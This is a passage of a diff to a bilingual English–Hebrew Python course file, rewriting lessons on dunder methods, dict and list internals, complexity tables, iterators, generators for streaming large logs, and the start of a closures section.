 <tr><td><code>f(...)</code></td><td><code>__call__</code></td><td>אובייקטים שאפשר לקרוא להם: decorators עם state, strategies.</td></tr>
 <tr><td>גישה ל-<code>obj.attr</code> שלא קיים</td><td><code>__getattr__</code></td><td>רק כשהחיפוש נכשל; <code>__getattribute__</code> רץ בכל גישה (איטי, כמעט אף פעם לא צריך).</td></tr>
 </table>
+<p>מחלקה קטנה צריכה רק כמה מהן כדי להרגיש כמו חלק מהשפה. ה-connection pool הזה תומך ב-<code>len()</code>, בלולאת <code>for</code> וב-<code>with</code>:</p>
 <pre>class Pool:
     def __init__(self, conns): self._conns = list(conns)
     def __len__(self):  return len(self._conns)
@@ -237,25 +268,32 @@ e in seen                        # False: it sits in the bucket of the OLD hash<
         for c in self._conns: c.close()
         return False                      # don't swallow exceptions
     def __repr__(self): return f"Pool(size={len(self)})"</pre>
-<p>החיפוש עובר דרך ה-type, לא דרך המופע: <code>len(x)</code> קורא ל-<code>type(x).__len__(x)</code>, ולכן <code>x.__len__ = ...</code> על מופע לא משנה כלום. <code>__slots__ = ("host", "port")</code> מבטל את ה-<code>__dict__</code> של כל מופע: בערך 40-60% פחות זיכרון לאובייקט כשיש מיליוני אובייקטים קטנים, ושגיאת כתיב כמו <code>e.prot = 1</code> זורקת <code>AttributeError</code>.</p>`
+<p>כשכותבים <code>with Pool(conns) as p:</code> החיבורים נסגרים גם אם הבלוק זורק, כי Python קורא ל-<code>__exit__</code> בכל מקרה. ובתוך log ה-pool מופיע בתור <code>Pool(size=8)</code> ולא בתור כתובת בזיכרון.</p>
+<p>החיפוש אחרי המתודות האלה נעשה על ה-type, לא על המופע: <code>len(x)</code> קורא ל-<code>type(x).__len__(x)</code>. לכן אם תכתוב <code>x.__len__ = ...</code> על מופע אחד, שום דבר לא ישתנה.</p>
+<p>עוד שם מיוחד אחד קשור לזיכרון. <code>__slots__ = ("host", "port")</code> מבטל את ה-<code>__dict__</code> שכל מופע סוחב בדרך כלל. כשיש מיליוני אובייקטים קטנים זה חוסך בערך 40-60% מהזיכרון לאובייקט, ושגיאת כתיב כמו <code>e.prot = 1</code> זורקת <code>AttributeError</code> במקום ליצור בשקט שדה חדש.</p>
+<p>בטבלה ראינו ש-<code>in</code> יכול לעלות O(n). כמה הוא עולה על dict ועל list, ולמה?</p>`
       }
     },
     {
-      h: { en: "How dict and list really work (and the complexity table)", he: "איך dict ו-list עובדים באמת (וטבלת הסיבוכיות)" },
+      h: { en: "What a line costs: inside dict and list", he: "כמה עולה שורה: מה יש בתוך dict ו-list" },
       body: {
-        en: `<p><strong>dict</strong> (CPython 3.6+ "compact dict") is two arrays: a sparse <em>indices</em> table and a dense <em>entries</em> array of <code>(hash, key, value)</code> in insertion order. Lookup: compute <code>hash(key)</code>, take the low bits as a slot in the indices table, follow it to an entry, compare the stored hash and then the key with <code>==</code>. On collision it probes other slots (open addressing with a perturbed probe sequence, not chaining). When the table is about 2/3 full it resizes and reinserts everything: one O(n) step that keeps the average at O(1).</p>
+        en: `<p>A <strong>dict</strong> in CPython (the "compact dict", since 3.6) is two arrays. One is a sparse table of <em>indices</em>. The other is a dense array of <em>entries</em>, <code>(hash, key, value)</code>, in insertion order. To find a key, Python computes <code>hash(key)</code>, uses its low bits as a slot in the indices table, and follows that slot to an entry. There it compares the stored hash, and then the key itself with <code>==</code>.</p>
+<p>If another key already holds the slot, Python tries other slots in a scrambled order. This is called open addressing (the alternative, chaining, keeps a list in each slot). When the table is about 2/3 full it grows and everything is inserted again. That single step is O(n), but it's rare enough to keep the average at O(1).</p>
+<p>Three things follow from this structure:</p>
 <ul>
-<li>Insertion order is a <strong>language guarantee since Python 3.7</strong> (a side effect of the dense entries array in 3.6).</li>
-<li>Deleting leaves a "dummy" slot so probe chains don't break; heavy delete/insert churn can keep a dict larger than its content.</li>
-<li><code>set</code> is a similar hash table with keys only (and no ordering guarantee).</li>
+<li>Insertion order is a <strong>language guarantee since Python 3.7</strong>. In 3.6 it was only a side effect of the dense entries array.</li>
+<li>Deleting leaves a "dummy" slot, so that searches which passed through it still work. After many deletes and inserts, a dict can be larger than its content.</li>
+<li>A <code>set</code> is a similar hash table with keys only, and it doesn't promise any order.</li>
 </ul>
-<p><strong>list</strong> is a dynamic array of pointers (8 bytes each on 64-bit). When it fills, CPython grows the allocation by about 1/8 plus a constant, so most appends just write into spare capacity. That is why <code>append</code> is <strong>amortized O(1)</strong> while <code>insert(0, x)</code> must shift every pointer: O(n).</p>
+<p>A <strong>list</strong> is simpler: an array of pointers, 8 bytes each on a 64-bit machine. When it fills up, CPython allocates about 1/8 more than it needs, plus a constant. You can watch it happen. The command prints the length and the size in bytes, and only when the size changes:</p>
 <pre>$ python -c "import sys; l=[]; [print(len(l), sys.getsizeof(l)) or l.append(0) for _ in range(18)]" | uniq -f1
 0 56       # empty list object header
 1 88       # capacity 4
 5 120      # capacity 8
 9 184      # capacity 16
 17 248     # capacity 24   (CPython 3.12, 64-bit)</pre>
+<p>Between the jumps, <code>append</code> only writes into free space. That's what <strong>amortized O(1)</strong> means: one append in a while is expensive, and the average is constant. <code>insert(0, x)</code> gets no such help. It must move every pointer one place, each time, so it's O(n).</p>
+<p>This table collects the costs you'll need most. The right column is where people get hurt:</p>
 <table>
 <tr><th>Operation</th><th>Average</th><th>Watch out</th></tr>
 <tr><td><code>list.append / pop()</code></td><td>O(1) amortized</td><td>Occasional O(n) resize</td></tr>
@@ -268,20 +306,26 @@ e in seen                        # False: it sits in the bucket of the OLD hash<
 <tr><td><code>heapq.heappush / heappop</code></td><td>O(log n)</td><td>Min-heap only; negate for max</td></tr>
 <tr><td><code>str += str</code> in a loop</td><td>O(n) each</td><td>Use <code>"".join(parts)</code></td></tr>
 </table>
-<blockquote>💡 Real world: a dedupe job did <code>if event_id not in seen_list</code> over 2M events: about 2 trillion comparisons, 40 minutes. Switching <code>seen_list</code> to a <code>set</code> made it 3 seconds. Most "Python is slow" tickets are an O(n) operation inside a loop.</blockquote>`,
-        he: `<p><strong>dict</strong> (ה-"compact dict" של CPython מגרסה 3.6) הוא שני מערכים: טבלת <em>indices</em> דלילה ומערך <em>entries</em> צפוף של <code>(hash, key, value)</code> לפי סדר ההכנסה. חיפוש: מחשבים <code>hash(key)</code>, לוקחים את הביטים הנמוכים כ-slot בטבלת ה-indices, עוברים ממנו לרשומה, משווים את ה-hash השמור ואז את המפתח עם <code>==</code>. בהתנגשות בודקים slots אחרים (open addressing עם רצף בדיקות מעורבל, לא chaining). כשהטבלה מלאה בערך ב-2/3 היא גדלה ומכניסה מחדש את הכל: צעד אחד של O(n) ששומר על ממוצע של O(1).</p>
+<blockquote>💡 Real world: a dedupe job did <code>if event_id not in seen_list</code> over 2M events: about 2 trillion comparisons, 40 minutes. Switching <code>seen_list</code> to a <code>set</code> made it 3 seconds. Most "Python is slow" tickets are an O(n) operation inside a loop.</blockquote>
+<p>Back to the ticket. The function was <code>def add_tag(tag, tags=[])</code>, and now you can read it: one list, created once, with a name that every request shares. Restarting the worker ran <code>def</code> again and created a new empty list, so the bug seemed to be fixed until two customers met in the same worker.</p>
+<p>What to remember: variables are labels on objects, equal objects must have equal hashes, and the cost of a line depends on the structure under it. Next, see what <code>for</code> and <code>with</code> do with the dunder methods from this lesson, in <a href="#/lesson/py-iterators-generators-decorators">iterators, generators and decorators</a>. When memory is the problem, continue to <a href="#/lesson/py-performance-memory">performance and memory</a>.</p>`,
+        he: `<p><strong>dict</strong> ב-CPython (ה-"compact dict", מגרסה 3.6) הוא שני מערכים. אחד הוא טבלת <em>indices</em> דלילה. השני הוא מערך <em>entries</em> צפוף של <code>(hash, key, value)</code>, לפי סדר ההכנסה. כדי למצוא מפתח מחשבים <code>hash(key)</code>, משתמשים בביטים הנמוכים שלו כ-slot בטבלת ה-indices, ועוברים מה-slot לרשומה. שם משווים את ה-hash השמור, ואז את המפתח עצמו עם <code>==</code>.</p>
+<p>אם מפתח אחר כבר תפס את ה-slot, בודקים slots אחרים בסדר מעורבל. לזה קוראים open addressing (החלופה, chaining, שומרת רשימה בכל slot). כשהטבלה מלאה בערך ב-2/3 היא גדלה, והכל מוכנס מחדש. הצעד הזה הוא O(n), אבל הוא נדיר מספיק כדי שהממוצע יישאר O(1).</p>
+<p>שלושה דברים נובעים מהמבנה הזה:</p>
 <ul>
-<li>סדר ההכנסה הוא <strong>הבטחה של השפה מאז Python 3.7</strong> (בגרסה 3.6 זה היה תוצר לוואי של מערך ה-entries הצפוף).</li>
-<li>מחיקה משאירה slot מסוג "dummy" כדי לא לשבור את רצפי הבדיקה; הרבה מחיקות והכנסות יכולות להשאיר dict גדול יותר מהתוכן שלו.</li>
-<li><code>set</code> הוא hash table דומה עם מפתחות בלבד (ובלי הבטחה לסדר).</li>
+<li>סדר ההכנסה הוא <strong>הבטחה של השפה מאז Python 3.7</strong>. בגרסה 3.6 הוא היה רק תוצר לוואי של מערך ה-entries הצפוף.</li>
+<li>מחיקה משאירה slot מסוג "dummy", כדי שחיפושים שעברו דרכו ימשיכו לעבוד. אחרי הרבה מחיקות והכנסות, dict יכול להיות גדול יותר מהתוכן שלו.</li>
+<li><code>set</code> הוא hash table דומה עם מפתחות בלבד, והוא לא מבטיח שום סדר.</li>
 </ul>
-<p><strong>list</strong> הוא מערך דינמי של מצביעים (8 בתים כל אחד ב-64 ביט). כשהוא מתמלא, CPython מגדיל את ההקצאה בערך ב-1/8 ועוד קבוע, כך שרוב ה-appends פשוט כותבים לקיבולת הפנויה. בגלל זה <code>append</code> הוא <strong>O(1) amortized</strong>, בזמן ש-<code>insert(0, x)</code> חייב להזיז את כל המצביעים: O(n).</p>
+<p><strong>list</strong> הוא פשוט יותר: מערך של מצביעים, 8 בתים כל אחד במכונת 64 ביט. כשהוא מתמלא, CPython מקצה בערך 1/8 יותר ממה שצריך, ועוד קבוע. אפשר לראות את זה קורה. הפקודה מדפיסה את האורך ואת הגודל בבתים, ורק כשהגודל משתנה:</p>
 <pre>$ python -c "import sys; l=[]; [print(len(l), sys.getsizeof(l)) or l.append(0) for _ in range(18)]" | uniq -f1
 0 56       # empty list object header
 1 88       # capacity 4
 5 120      # capacity 8
 9 184      # capacity 16
 17 248     # capacity 24   (CPython 3.12, 64-bit)</pre>
+<p>בין הקפיצות, <code>append</code> רק כותב למקום פנוי. זו המשמעות של <strong>O(1) amortized</strong>: פעם בכמה זמן append אחד יקר, והממוצע קבוע. ל-<code>insert(0, x)</code> אין עזרה כזאת. הוא חייב להזיז את כל המצביעים מקום אחד, בכל קריאה, ולכן הוא O(n).</p>
+<p>הטבלה מרכזת את העלויות שתצטרך הכי הרבה. בעמודה האחרונה נמצאים המקומות שבהם אנשים נפגעים:</p>
 <table>
 <tr><th>פעולה</th><th>ממוצע</th><th>שים לב</th></tr>
 <tr><td><code>list.append / pop()</code></td><td>O(1) amortized</td><td>מדי פעם resize של O(n)</td></tr>
@@ -294,7 +338,9 @@ e in seen                        # False: it sits in the bucket of the OLD hash<
 <tr><td><code>heapq.heappush / heappop</code></td><td>O(log n)</td><td>רק min-heap; ל-max הופכים סימן</td></tr>
 <tr><td><code>str += str</code> בתוך לולאה</td><td>O(n) כל פעם</td><td>השתמש ב-<code>"".join(parts)</code></td></tr>
 </table>
-<blockquote>💡 מהשטח: job של dedupe הריץ <code>if event_id not in seen_list</code> על 2M אירועים: בערך 2 טריליון השוואות, 40 דקות. החלפה של <code>seen_list</code> ל-<code>set</code> הורידה את זה ל-3 שניות. רוב ה-tickets של "Python איטי" הם פעולת O(n) בתוך לולאה.</blockquote>`
+<blockquote>💡 מהשטח: job של dedupe הריץ <code>if event_id not in seen_list</code> על 2M אירועים: בערך 2 טריליון השוואות, 40 דקות. החלפה של <code>seen_list</code> ל-<code>set</code> הורידה את זה ל-3 שניות. רוב ה-tickets של "Python איטי" הם פעולת O(n) בתוך לולאה.</blockquote>
+<p>נחזור ל-ticket. הפונקציה הייתה <code>def add_tag(tag, tags=[])</code>, ועכשיו אתה יודע לקרוא אותה: list אחד, שנוצר פעם אחת, עם שם שכל הבקשות חולקות. הפעלה מחדש של ה-worker הריצה שוב את ה-<code>def</code> ויצרה list ריק חדש, ולכן הבאג נראה פתור עד ששני לקוחות נפגשו באותו worker.</p>
+<p>מה לזכור: משתנים הם מדבקות על אובייקטים, לאובייקטים שווים חייב להיות hash שווה, והעלות של שורה תלויה במבנה שמתחתיה. בשיעור על <a href="#/lesson/py-iterators-generators-decorators">iterators, generators ו-decorators</a> תראה מה <code>for</code> ו-<code>with</code> עושים עם ה-dunder methods מכאן. וכשהבעיה היא זיכרון, המשך לשיעור על <a href="#/lesson/py-performance-memory">ביצועים וזיכרון</a>.</p>`
       }
     }
   ],
@@ -377,15 +423,21 @@ INFRA.lessons.push({
     en: "A for loop is just iter() + next() until StopIteration. Generators make that protocol lazy, so a pipeline can stream a 50 GB log in constant memory. Closures capture variables, not values (hence the lambda-in-loop bug). A decorator is a function that wraps a function; use functools.wraps. A context manager guarantees cleanup with __enter__/__exit__ or @contextmanager.",
     he: "לולאת for היא רק iter() ועוד next() עד StopIteration. Generators הופכים את הפרוטוקול הזה לעצל, כך ש-pipeline יכול לעבור על לוג של 50 GB בזיכרון קבוע. Closures תופסים משתנים, לא ערכים (מכאן הבאג של lambda בתוך לולאה). Decorator הוא פונקציה שעוטפת פונקציה; משתמשים ב-functools.wraps. Context manager מבטיח ניקוי בעזרת __enter__/__exit__ או @contextmanager."
   },
+  intro: {
+    en: `<p>Your first task on the new team sounds small: find the ten API paths that return the most errors. The logs are 50 GB of gzipped JSON, and the machine has 2 GB of RAM. You write a script that reads the lines into a list, parses them into a second list and counts. On yesterday's sample file it works. On the real directory the kernel kills it after a few minutes.</p>
+<p>The fix doesn't need a bigger machine. It needs the protocol behind the <code>for</code> loop, which lets a program hold one line at a time. This lesson starts there and then uses the same few ideas to build things you'll meet in every Python codebase: closures, a retry decorator, and context managers that clean up after themselves.</p>`,
+    he: `<p>המשימה הראשונה שלך בצוות החדש נשמעת קטנה: למצוא את עשרת ה-paths ב-API שמחזירים הכי הרבה שגיאות. הלוגים הם 50 GB של JSON דחוס ב-gzip, ולמכונה יש 2 GB של RAM. אתה כותב סקריפט שקורא את השורות ל-list, מפענח אותן ל-list שני וסופר. על קובץ הדוגמה מאתמול הוא עובד. על התיקייה האמיתית ה-kernel הורג אותו אחרי כמה דקות.</p>
+<p>הפתרון הוא לא מכונה גדולה יותר. הוא נמצא בפרוטוקול שמאחורי לולאת <code>for</code>, שמאפשר לתוכנית להחזיק שורה אחת בכל רגע. השיעור מתחיל שם, ומשתמש באותם רעיונות כדי לבנות דברים שתפגוש בכל קוד Python: closures, decorator של retry, ו-context managers שמנקים אחרי עצמם.</p>`
+  },
   analogy: {
     en: "A list is a buffet: every dish is cooked and on the table before you take the first bite, and the table must be big enough for all of it. A generator is a sushi conveyor: the chef makes the next plate only when you take the previous one, so the counter never holds more than a few plates, however long you eat. A decorator is a gift wrapper: the present inside is unchanged, but everyone who receives it goes through the wrapping first. A context manager is a hotel key card: you get the room on check-in and lose access at check-out, even if you leave in a hurry.",
     he: "list הוא מזנון: כל המנות מבושלות ועל השולחן לפני הביס הראשון, והשולחן חייב להיות גדול מספיק לכולן. generator הוא מסוע סושי: השף מכין את הצלחת הבאה רק כשלקחת את הקודמת, אז על הדלפק אף פעם אין יותר מכמה צלחות, לא משנה כמה זמן אתה אוכל. decorator הוא עטיפת מתנה: המתנה בפנים לא משתנה, אבל כל מי שמקבל אותה עובר קודם דרך העטיפה. context manager הוא כרטיס מפתח של מלון: מקבלים את החדר ב-check-in ומאבדים גישה ב-check-out, גם אם יוצאים בריצה."
   },
   sections: [
     {
-      h: { en: "The iterator protocol: what a for loop really does", he: "פרוטוקול ה-iterator: מה לולאת for עושה באמת" },
+      h: { en: "What a for loop really does", he: "מה לולאת for עושה באמת" },
       body: {
-        en: `<p>An <strong>iterable</strong> has <code>__iter__</code> that returns an <strong>iterator</strong>. An iterator has <code>__next__</code> that returns the next item or raises <code>StopIteration</code>, and its own <code>__iter__</code> returns itself. A <code>for</code> loop is exactly:</p>
+        en: `<p>Two words are easy to confuse here. An <strong>iterable</strong> is anything you can loop over: it has an <code>__iter__</code> method that returns an <strong>iterator</strong>. The iterator does the work. Its <code>__next__</code> returns the next item, or raises <code>StopIteration</code> when nothing is left, and its own <code>__iter__</code> returns itself. A <code>for</code> loop is exactly this:</p>
 <pre>it = iter(obj)            # obj.__iter__()
 while True:
     try:
@@ -393,11 +445,7 @@ while True:
     except StopIteration:
         break
     body(x)</pre>
-<ul>
-<li>A <code>list</code> is iterable but not an iterator: every <code>iter(lst)</code> is a fresh cursor, so you can loop twice.</li>
-<li>A file object, a generator and <code>map()/zip()/filter()</code> results <em>are</em> iterators: <strong>one pass only</strong>. The second loop silently yields nothing.</li>
-<li><code>itertools</code> is the toolbox: <code>islice</code> (take N lazily), <code>chain</code>, <code>groupby</code> (on sorted input!), <code>batched</code> (3.12+, chunk into tuples of N), <code>tee</code>, <code>pairwise</code> (3.10+).</li>
-</ul>
+<p>A <code>list</code> is an iterable but not an iterator. Each <code>iter(lst)</code> gives a fresh cursor, so you can loop over a list as many times as you like. A file object, a generator and the results of <code>map()/zip()/filter()</code> <em>are</em> iterators, so they give you <strong>one pass only</strong>. The second loop yields nothing, and there is no error. You can see it in the first example here:</p>
 <pre>&gt;&gt;&gt; rows = map(str.upper, ["a", "b"])
 &gt;&gt;&gt; list(rows), list(rows)
 (['A', 'B'], [])          # exhausted after the first pass
@@ -407,8 +455,10 @@ while True:
 (0, 1, 2, 3)
 (4, 5, 6, 7)
 (8, 9)                    # perfect for bulk API calls of max 4 items</pre>
-<blockquote>⚠️ Production tip: a function that receives "an iterable" and loops over it twice (once to validate, once to process) works in tests with a list and silently processes nothing in production when someone passes a generator. Either document "sequence", call <code>list()</code> once at the top, or do it in one pass.</blockquote>`,
-        he: `<p>ל-<strong>iterable</strong> יש <code>__iter__</code> שמחזיר <strong>iterator</strong>. ל-iterator יש <code>__next__</code> שמחזיר את הפריט הבא או זורק <code>StopIteration</code>, וה-<code>__iter__</code> שלו מחזיר את עצמו. לולאת <code>for</code> היא בדיוק:</p>
+<p>The second <code>list(rows)</code> is empty because the first one used up the iterator. The other example uses <code>itertools</code>, the standard toolbox for iterators. <code>batched</code> (3.12+) cuts a stream into tuples of N. You'll also use <code>islice</code> (take N items lazily), <code>chain</code>, <code>groupby</code> (the input must be sorted!), <code>tee</code> and <code>pairwise</code> (3.10+).</p>
+<blockquote>⚠️ Production tip: a function that receives "an iterable" and loops over it twice (once to validate, once to process) works in tests with a list and silently processes nothing in production when someone passes a generator. Either document "sequence", call <code>list()</code> once at the top, or do it in one pass.</blockquote>
+<p>One pass sounds like a limitation. For a 50 GB log it's exactly what you want, if you can write such an iterator without a class full of methods.</p>`,
+        he: `<p>יש כאן שתי מילים שקל לבלבל ביניהן. <strong>iterable</strong> הוא כל דבר שאפשר לעבור עליו בלולאה: יש לו מתודה <code>__iter__</code> שמחזירה <strong>iterator</strong>. ה-iterator הוא זה שעובד. ה-<code>__next__</code> שלו מחזיר את הפריט הבא, או זורק <code>StopIteration</code> כשלא נשאר כלום, וה-<code>__iter__</code> שלו מחזיר את עצמו. לולאת <code>for</code> היא בדיוק זה:</p>
 <pre>it = iter(obj)            # obj.__iter__()
 while True:
     try:
@@ -416,11 +466,7 @@ while True:
     except StopIteration:
         break
     body(x)</pre>
-<ul>
-<li><code>list</code> הוא iterable אבל לא iterator: כל <code>iter(lst)</code> הוא סמן חדש, אז אפשר לעבור עליו פעמיים.</li>
-<li>אובייקט קובץ, generator והתוצאות של <code>map()/zip()/filter()</code> <em>הם</em> iterators: <strong>מעבר אחד בלבד</strong>. הלולאה השנייה פשוט לא מחזירה כלום, בלי שגיאה.</li>
-<li><code>itertools</code> הוא ארגז הכלים: <code>islice</code> (לקחת N בעצלות), <code>chain</code>, <code>groupby</code> (על קלט ממוין!), <code>batched</code> (מגרסה 3.12, חלוקה ל-tuples בגודל N), <code>tee</code>, <code>pairwise</code> (מגרסה 3.10).</li>
-</ul>
+<p><code>list</code> הוא iterable אבל לא iterator. כל <code>iter(lst)</code> נותן סמן חדש, ולכן אפשר לעבור על list כמה פעמים שרוצים. אובייקט קובץ, generator והתוצאות של <code>map()/zip()/filter()</code> <em>הם</em> iterators, ולכן יש להם <strong>מעבר אחד בלבד</strong>. הלולאה השנייה לא מחזירה כלום, ואין שום שגיאה. רואים את זה בדוגמה הראשונה כאן:</p>
 <pre>&gt;&gt;&gt; rows = map(str.upper, ["a", "b"])
 &gt;&gt;&gt; list(rows), list(rows)
 (['A', 'B'], [])          # exhausted after the first pass
@@ -430,13 +476,16 @@ while True:
 (0, 1, 2, 3)
 (4, 5, 6, 7)
 (8, 9)                    # perfect for bulk API calls of max 4 items</pre>
-<blockquote>⚠️ טיפ לפרודקשן: פונקציה שמקבלת "iterable" ועוברת עליו פעמיים (פעם לבדיקה, פעם לעיבוד) עובדת בבדיקות עם list, ובפרודקשן לא מעבדת כלום כשמישהו מעביר generator. או שתתעד שצריך sequence, או שתקרא ל-<code>list()</code> פעם אחת בהתחלה, או שתעשה הכל במעבר אחד.</blockquote>`
+<p>ה-<code>list(rows)</code> השני ריק, כי הראשון כבר ניצל את ה-iterator עד הסוף. הדוגמה השנייה משתמשת ב-<code>itertools</code>, ארגז הכלים הסטנדרטי ל-iterators. הפונקציה <code>batched</code> (מגרסה 3.12) חותכת זרם ל-tuples בגודל N. תשתמש גם ב-<code>islice</code> (לקחת N פריטים בעצלות), ב-<code>chain</code>, ב-<code>groupby</code> (הקלט חייב להיות ממוין!), ב-<code>tee</code> וב-<code>pairwise</code> (מגרסה 3.10).</p>
+<blockquote>⚠️ טיפ לפרודקשן: פונקציה שמקבלת "iterable" ועוברת עליו פעמיים (פעם לבדיקה, פעם לעיבוד) עובדת בבדיקות עם list, ובפרודקשן לא מעבדת כלום כשמישהו מעביר generator. או שתתעד שצריך sequence, או שתקרא ל-<code>list()</code> פעם אחת בהתחלה, או שתעשה הכל במעבר אחד.</blockquote>
+<p>מעבר אחד נשמע כמו מגבלה. בלוג של 50 GB זה בדיוק מה שצריך, אם רק אפשר לכתוב iterator כזה בלי מחלקה מלאה במתודות.</p>`
       }
     },
     {
-      h: { en: "Generators: lazy pipelines over a 50 GB log", he: "Generators: pipelines עצלים על לוג של 50 GB" },
+      h: { en: "Generators: 50 GB, one line at a time", he: "Generators: לוג של 50 GB, שורה אחת בכל פעם" },
       body: {
-        en: `<p>A function containing <code>yield</code> returns a <strong>generator</strong> object when called; nothing runs until the first <code>next()</code>. Each <code>yield</code> suspends the frame (locals and position kept) and hands a value out. <code>yield from sub</code> delegates to another iterable (and forwards <code>send()</code>/<code>throw()</code>), which keeps pipelines composable.</p>
+        en: `<p>A <strong>generator</strong> is the short way to write an iterator. When a function contains <code>yield</code>, calling it runs nothing and returns a generator object. The first <code>next()</code> runs the body up to the first <code>yield</code>, which hands out a value and pauses the function with its local variables and its position kept. The next <code>next()</code> continues from there.</p>
+<p>One more tool makes generators easy to combine: <code>yield from sub</code> hands the work to another iterable (and forwards <code>send()</code>/<code>throw()</code> to it). Here is the whole log task. Read it from the bottom up, because the <code>Counter</code> at the end is what pulls everything:</p>
 <pre>import gzip, json
 from pathlib import Path
 from collections import Counter
@@ -460,7 +509,8 @@ def errors_only(events):
 paths = sorted(Path("/var/log/api").glob("access-*.log*"))
 top = Counter(e["path"] for e in errors_only(parse(read_lines(paths))))
 print(top.most_common(10))</pre>
-<p>Memory stays flat (one line, one dict, the Counter) whether the logs are 50 MB or 50 GB: the work is pulled through the chain one item at a time. The same code with list comprehensions at each stage would try to hold every line, then every parsed dict, in RAM: OOM-killed at a few GB.</p>
+<p>When <code>Counter</code> asks for an item, the request goes up the chain, and one line comes down. In memory there is one line, one dict and the Counter, whether the logs are 50 MB or 50 GB. With a list comprehension at each stage, the same code would try to hold all the lines and then all the parsed dicts, and that's the version that got killed.</p>
+<p>The line with parentheses in <code>errors_only</code> is a <em>generator expression</em>. It differs from a list comprehension by one character on each side, and by everything in this table:</p>
 <table>
 <tr><th></th><th>List comprehension <code>[f(x) for x in xs]</code></th><th>Generator expression <code>(f(x) for x in xs)</code></th></tr>
 <tr><td>Evaluation</td><td>Eager, all at once</td><td>Lazy, on demand</td></tr>
@@ -468,8 +518,11 @@ print(top.most_common(10))</pre>
 <tr><td>Reusable / indexable / <code>len()</code></td><td>Yes</td><td>No: one pass, no len</td></tr>
 <tr><td>Faster when</td><td>You need all results, or iterate several times (small data)</td><td>Streaming, early exit (<code>any()</code>, <code>next()</code>), huge or infinite input</td></tr>
 </table>
-<blockquote>💡 Real world: <code>sum(len(l) for l in open(path))</code> counts bytes in a 20 GB file using about 10 MB RSS. <code>sum([len(l) for l in open(path)])</code> (note the brackets) builds a list of 200M ints first.</blockquote>`,
-        he: `<p>פונקציה שמכילה <code>yield</code> מחזירה כשקוראים לה אובייקט <strong>generator</strong>; שום דבר לא רץ עד ה-<code>next()</code> הראשון. כל <code>yield</code> משהה את ה-frame (המשתנים המקומיים והמיקום נשמרים) ומוציא ערך החוצה. <code>yield from sub</code> מאציל ל-iterable אחר (ומעביר הלאה <code>send()</code>/<code>throw()</code>), וזה מה ששומר על pipelines שאפשר להרכיב.</p>
+<p>Lazy isn't always better. For small data that you need twice, a list is simpler and faster. For a big file, the type of the brackets decides whether the program survives:</p>
+<blockquote>💡 Real world: <code>sum(len(l) for l in open(path))</code> counts the characters in a 20 GB file using about 10 MB RSS. <code>sum([len(l) for l in open(path)])</code> (note the brackets) builds a list of 200M ints first.</blockquote>
+<p>A paused generator remembers its variables. Ordinary nested functions remember variables too, in a way that surprises almost everyone once.</p>`,
+        he: `<p><strong>generator</strong> הוא הדרך הקצרה לכתוב iterator. כשפונקציה מכילה <code>yield</code>, הקריאה לה לא מריצה כלום ומחזירה אובייקט generator. ה-<code>next()</code> הראשון מריץ את הגוף עד ה-<code>yield</code> הראשון, שמוציא ערך החוצה ומשהה את הפונקציה, כשהמשתנים המקומיים והמיקום שלה נשמרים. ה-<code>next()</code> הבא ממשיך משם.</p>
+<p>עוד כלי אחד עוזר לחבר generators זה לזה: <code>yield from sub</code> מעביר את העבודה ל-iterable אחר (ומעביר אליו גם <code>send()</code>/<code>throw()</code>). הנה כל משימת הלוגים. קרא אותה מלמטה למעלה, כי ה-<code>Counter</code> שבסוף הוא מי שמושך את הכל:</p>
 <pre>import gzip, json
 from pathlib import Path
 from collections import Counter
@@ -493,7 +546,8 @@ def errors_only(events):
 paths = sorted(Path("/var/log/api").glob("access-*.log*"))
 top = Counter(e["path"] for e in errors_only(parse(read_lines(paths))))
 print(top.most_common(10))</pre>
-<p>הזיכרון נשאר שטוח (שורה אחת, dict אחד וה-Counter), בין אם הלוגים שוקלים 50 MB או 50 GB: העבודה נמשכת דרך השרשרת פריט אחד בכל פעם. אותו קוד עם list comprehension בכל שלב היה מנסה להחזיק ב-RAM את כל השורות ואז את כל ה-dicts: OOM-kill אחרי כמה GB.</p>
+<p>כש-<code>Counter</code> מבקש פריט, הבקשה עולה במעלה השרשרת, ושורה אחת יורדת בחזרה. בזיכרון יש שורה אחת, dict אחד וה-Counter, בין אם הלוגים שוקלים 50 MB או 50 GB. עם list comprehension בכל שלב, אותו קוד היה מנסה להחזיק את כל השורות ואז את כל ה-dicts, וזו בדיוק הגרסה שנהרגה.</p>
+<p>השורה עם הסוגריים העגולים ב-<code>errors_only</code> היא <em>generator expression</em>. ההבדל בכתיבה בינה לבין list comprehension הוא תו אחד בכל צד, וההבדל בהתנהגות הוא כל מה שבטבלה:</p>
 <table>
 <tr><th></th><th>List comprehension <code>[f(x) for x in xs]</code></th><th>Generator expression <code>(f(x) for x in xs)</code></th></tr>
 <tr><td>חישוב</td><td>מיידי, הכל בבת אחת</td><td>עצל, לפי דרישה</td></tr>
@@ -501,13 +555,15 @@ print(top.most_common(10))</pre>
 <tr><td>שימוש חוזר, אינדקס, <code>len()</code></td><td>כן</td><td>לא: מעבר אחד, בלי len</td></tr>
 <tr><td>עדיף כש-</td><td>צריך את כל התוצאות או לעבור כמה פעמים (מידע קטן)</td><td>streaming, יציאה מוקדמת (<code>any()</code>, <code>next()</code>), קלט ענק או אינסופי</td></tr>
 </table>
-<blockquote>💡 מהשטח: <code>sum(len(l) for l in open(path))</code> סופר בתים בקובץ של 20 GB עם בערך 10 MB של RSS. <code>sum([len(l) for l in open(path)])</code> (שים לב לסוגריים המרובעים) בונה קודם list של 200M מספרים.</blockquote>`
+<p>עצל הוא לא תמיד טוב יותר. למידע קטן שצריך פעמיים, list פשוט ומהיר יותר. בקובץ גדול, סוג הסוגריים קובע אם התוכנית תשרוד:</p>
+<blockquote>💡 מהשטח: <code>sum(len(l) for l in open(path))</code> סופר את התווים בקובץ של 20 GB עם בערך 10 MB של RSS. <code>sum([len(l) for l in open(path)])</code> (שים לב לסוגריים המרובעים) בונה קודם list של 200M מספרים.</blockquote>
+<p>generator מושהה זוכר את המשתנים שלו. גם פונקציות מקוננות רגילות זוכרות משתנים, בדרך שמפתיעה כמעט כל אחד פעם אחת.</p>`
       }
     },
     {
-      h: { en: "Closures and the late-binding bug", he: "Closures והבאג של late binding" },
+      h: { en: "Closures: the function remembers the variable, not the value", he: "Closures: הפונקציה זוכרת את המשתנה, לא את הערך" },
       body: {
-        en: `<p>A <strong>closure</strong> is a nested function that remembers variables from the enclosing scope. It captures the <em>variable</em> (a cell), not its value at definition time. Lookups happen when the inner function <em>runs</em>.</p>
